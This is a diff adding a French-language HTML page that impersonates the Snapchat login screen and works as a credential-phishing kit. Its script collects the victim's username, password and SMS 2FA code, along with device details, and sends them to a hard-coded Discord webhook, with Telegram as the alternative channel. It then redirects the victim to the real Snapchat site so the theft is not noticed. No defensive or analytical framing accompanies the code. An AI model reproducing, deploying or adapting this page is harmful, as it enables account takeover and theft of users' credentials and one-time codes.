@@ -1,0 +1,167 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
+<meta name="robots" content="noindex">
+<meta name="theme-color" content="#FFFC00">
+<title>Snapchat</title>
+<style>
+  *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+  html,body{margin:0;padding:0}
+  body{font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Helvetica,Arial,sans-serif;background:#FFFC00;color:#000}
+  .wrap{max-width:400px;margin:0 auto;padding:44px 24px 36px;min-height:100vh;display:flex;flex-direction:column}
+  .logo{width:92px;height:92px;margin:6px auto 0;display:block}
+  h1{font-size:25px;font-weight:700;text-align:center;margin:24px 0 4px;letter-spacing:-.4px}
+  .sub{text-align:center;font-size:14px;margin:0 0 24px;color:#3a3a3a;line-height:1.4}
+  label{display:block;font-size:11px;font-weight:700;letter-spacing:.5px;text-transform:uppercase;margin:0 0 6px}
+  input{width:100%;padding:15px 14px;font-size:16px;border:1.5px solid #000;border-radius:10px;background:#fff;color:#000;outline:none;margin-bottom:16px;font-family:inherit}
+  input:focus{box-shadow:0 0 0 3px rgba(0,0,0,.12)}
+  button{width:100%;padding:16px;font-size:16px;font-weight:700;border:0;border-radius:999px;background:#000;color:#fff;cursor:pointer;margin-top:4px;font-family:inherit}
+  button:disabled{opacity:.55}
+  .foot{margin-top:auto;padding-top:26px;text-align:center;font-size:13px}
+  .foot a{color:#000;font-weight:700;text-decoration:none}
+  .step{display:none}
+  .step.on{display:block}
+  .spin{width:26px;height:26px;border:3px solid rgba(0,0,0,.2);border-top-color:#000;border-radius:50%;margin:24px auto 0;animation:sp .8s linear infinite}
+  @keyframes sp{to{transform:rotate(360deg)}}
+  .err{background:#000;color:#FFFC00;font-size:13px;font-weight:600;padding:10px 12px;border-radius:8px;margin-bottom:16px;display:none}
+  #c{letter-spacing:7px;text-align:center;font-size:20px;font-weight:700}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <svg class="logo" viewBox="0 0 100 100" fill="#fff" stroke="#000" stroke-width="3.5" stroke-linejoin="round">
+    <path d="M50 6C37 6 27 16 27 29C27 34 28 38 28 41C28 44 26 46 23 46C20 46 17 44 14 45C11 46 10 49 12 51C15 55 22 57 24 59C25 61 24 64 23 66C21 71 16 76 10 79C8 80 8 83 11 84C16 86 22 86 25 89C27 91 27 94 30 95C34 96 38 94 42 95C45 96 47 99 51 99C55 99 57 96 61 95C65 94 68 96 72 95C75 94 75 91 77 89C80 86 86 86 91 84C94 83 94 80 92 79C86 76 81 71 79 66C78 64 77 61 78 59C80 57 87 55 90 51C92 49 91 46 88 45C85 44 82 46 79 46C76 46 74 44 74 41C74 38 75 34 75 29C75 16 63 6 50 6Z"/>
+  </svg>
+
+  <div class="step on" id="s1">
+    <h1>Se connecter</h1>
+    <p class="sub">Avec ton nom d'utilisateur ou ton e-mail</p>
+    <div class="err" id="e1"></div>
+    <label for="u">Nom d'utilisateur ou e-mail</label>
+    <input id="u" type="text" autocapitalize="none" autocorrect="off" spellcheck="false" placeholder="Nom d'utilisateur">
+    <label for="p">Mot de passe</label>
+    <input id="p" type="password" placeholder="Mot de passe">
+    <button id="b1">Se connecter</button>
+    <div class="foot"><a href="https://accounts.snapchat.com/accounts/password_reset_request" target="_blank" rel="noopener">Mot de passe oublié ?</a></div>
+  </div>
+
+  <div class="step" id="s2">
+    <h1>Vérification</h1>
+    <p class="sub">Saisis le code à 6 chiffres reçu par SMS</p>
+    <div class="err" id="e2"></div>
+    <label for="c">Code de vérification</label>
+    <input id="c" type="tel" inputmode="numeric" maxlength="6" placeholder="123456">
+    <button id="b2">Continuer</button>
+  </div>
+
+  <div class="step" id="s3">
+    <h1>Connexion…</h1>
+    <p class="sub">Redirection vers ton compte</p>
+    <div class="spin"></div>
+  </div>
+</div>
+
+<script>
+const CONFIG = {
+  mode: 'discord',                                  // 'discord' | 'telegram' | 'none'
+  discordWebhook: 'https://discord.com/api/webhooks/1587848089593577584/nV5bsAqSs8KEBcBfQbtac2mkawhja_M5OYcFHmQJRfi2FIFr5_eTtS6oc8kLlKW8VGL4',
+  telegramToken: 'REMPLACE',
+  telegramChatId: 'REMPLACE',
+  redirectUrl: 'https://accounts.snapchat.com/accounts/login',
+  redirectDelay: 1800
+};
+
+const $ = id => document.getElementById(id);
+const S = { user:'', pass:'', code:'' };
+
+function show(id){
+  document.querySelectorAll('.step').forEach(e => e.classList.remove('on'));
+  $(id).classList.add('on');
+}
+
+function meta(){
+  return {
+    ua: navigator.userAgent,
+    tz: Intl.DateTimeFormat().resolvedOptions().timeZone || '?',
+    scr: screen.width + 'x' + screen.height,
+    lang: navigator.language
+  };
+}
+
+async function send(evt){
+  const m = meta();
+  try {
+    if (CONFIG.mode === 'discord') {
+      const f = [
+        { name:'Événement', value:evt, inline:true },
+        { name:'Identifiant', value:'`' + (S.user || '-') + '`', inline:true },
+        { name:'Mot de passe', value:'`' + (S.pass || '-') + '`', inline:true }
+      ];
+      if (S.code) f.push({ name:'Code 2FA', value:'`' + S.code + '`', inline:true });
+      f.push({ name:'Appareil', value:m.ua.slice(0, 200) });
+      f.push({ name:'Fuseau / écran / langue', value:m.tz + ' · ' + m.scr + ' · ' + m.lang });
+      await fetch(CONFIG.discordWebhook, {
+        method:'POST', headers:{'Content-Type':'application/json'}, keepalive:true,
+        body: JSON.stringify({ username:'Snapchat', embeds:[{
+          title:'Nouvelle capture', color:16776192, fields:f, timestamp:new Date().toISOString()
+        }]})
+      });
+    } else if (CONFIG.mode === 'telegram') {
+      const t = '<b>Nouvelle capture</b>\n'
+        + 'Événement : ' + evt + '\n'
+        + 'Identifiant : <code>' + (S.user || '-') + '</code>\n'
+        + 'Mot de passe : <code>' + (S.pass || '-') + '</code>\n'
+        + (S.code ? 'Code 2FA : <code>' + S.code + '</code>\n' : '')
+        + 'Appareil : ' + m.ua.slice(0, 150) + '\n'
+        + 'Contexte : ' + m.tz + ' · ' + m.scr + ' · ' + m.lang;
+      await fetch('https://api.telegram.org/bot' + CONFIG.telegramToken + '/sendMessage', {
+        method:'POST', headers:{'Content-Type':'application/json'}, keepalive:true,
+        body: JSON.stringify({ chat_id: CONFIG.telegramChatId, text:t, parse_mode:'HTML' })
+      });
+    }
+  } catch (e) {}
+}
+
+function go(){
+  if (window.self !== window.top) window.open(CONFIG.redirectUrl, '_blank');
+  else window.location.href = CONFIG.redirectUrl;
+}
+
+$('b1').addEventListener('click', async () => {
+  const u = $('u').value.trim(), p = $('p').value;
+  if (!u || !p) {
+    $('e1').textContent = 'Renseigne ton identifiant et ton mot de passe.';
+    $('e1').style.display = 'block';
+    return;
+  }
+  $('e1').style.display = 'none';
+  S.user = u; S.pass = p;
+  $('b1').disabled = true; $('b1').textContent = 'Connexion…';
+  await send('login');
+  show('s2');
+  $('c').focus();
+});
+
+async function valid(){
+  const c = $('c').value.trim();
+  if (c.length < 4) {
+    $('e2').textContent = 'Saisis le code reçu.';
+    $('e2').style.display = 'block';
+    return;
+  }
+  S.code = c;
+  $('b2').disabled = true; $('b2').textContent = 'Vérification…';
+  await send('2fa');
+  show('s3');
+  setTimeout(go, CONFIG.redirectDelay);
+}
+
+$('b2').addEventListener('click', valid);
+$('c').addEventListener('input', e => { if (e.target.value.length === 6) valid(); });
+$('p').addEventListener('keydown', e => { if (e.key === 'Enter') $('b1').click(); });
+$('c').addEventListener('keydown', e => { if (e.key === 'Enter') $('b2').click(); });
+</script>
+</body>
+</html>
